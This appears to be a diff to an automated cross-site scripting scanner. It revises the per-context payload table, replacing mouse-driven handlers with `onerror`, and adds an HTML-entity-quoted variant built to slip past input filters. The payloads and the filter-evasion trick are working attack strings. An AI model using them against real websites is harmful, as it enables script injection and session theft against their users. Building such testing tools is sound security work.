@@ -53,16 +53,43 @@ def classify_reflection_context(body: str, marker: str) -> str:
     return "html_text"
 
 
+def _entity_quoted(marker_expr: str) -> str:
+    """The same assignment with its string quoting written as an HTML entity.
+
+    A filter that rejects raw characters sees ``&quot;`` and finds nothing to reject; the HTML
+    parser decodes it inside an attribute value, so the JavaScript that reaches the engine is
+    unchanged. This is the representation gap that has now defeated correct logic four times in
+    this project (``{{payload}}`` taken literally, a ``/``-stripping filter, ``%3D%3D``
+    padding, whole-response similarity) and it is the same shape: the bytes the filter reads
+    are not the bytes the interpreter runs.
+    """
+    return marker_expr.replace("`", "&quot;")
+
+
 def _heuristic_payloads(context: str, marker_expr: str) -> list[str]:
     img = f'<img src=x onerror="{marker_expr}">'
     svg = f'<svg onload="{marker_expr}">'
+    # `onerror` on an image whose src ends up empty or broken fires during load, and
+    # `autofocus`+`onfocus` fires on parse. `onmouseover`, which these two replace, could not
+    # fire at all: the probe navigates and fills inputs and never moves a pointer, so that
+    # payload occupied a slot it could never use. Nothing here raises the payload count for a
+    # context except the entity-quoted variant, which is confined to attribute contexts.
+    entity = _entity_quoted(marker_expr)
     table = {
         "js_double_string": [f'";{marker_expr};//', f"</script>{img}", f'"-{marker_expr}-"'],
         "js_single_string": [f"';{marker_expr};//", f"</script>{img}", f"'-{marker_expr}-'"],
         "js_code": [f";{marker_expr};", f"</script>{img}"],
         "html_comment": [f"--><img src=x onerror=\"{marker_expr}\">"],
-        "attribute_double": [f'"><img src=x onerror="{marker_expr}">', f'" onmouseover="{marker_expr}" x="'],
-        "attribute_single": [f"'><img src=x onerror=\"{marker_expr}\">", f"' onmouseover='{marker_expr}' x='"],
+        "attribute_double": [
+            f'"><img src=x onerror="{marker_expr}">',
+            f'" onerror="{marker_expr}" x="',
+            f'" onerror="{entity}" x="',
+        ],
+        "attribute_single": [
+            f"'><img src=x onerror=\"{marker_expr}\">",
+            f"' onerror='{marker_expr}' x='",
+            f"' onerror='{entity}' x='",
+        ],
         "tag": [f"><img src=x onerror=\"{marker_expr}\">", svg],
     }
     return table.get(context, [img, svg, f"<img src=x onerror='{marker_expr}'>"])
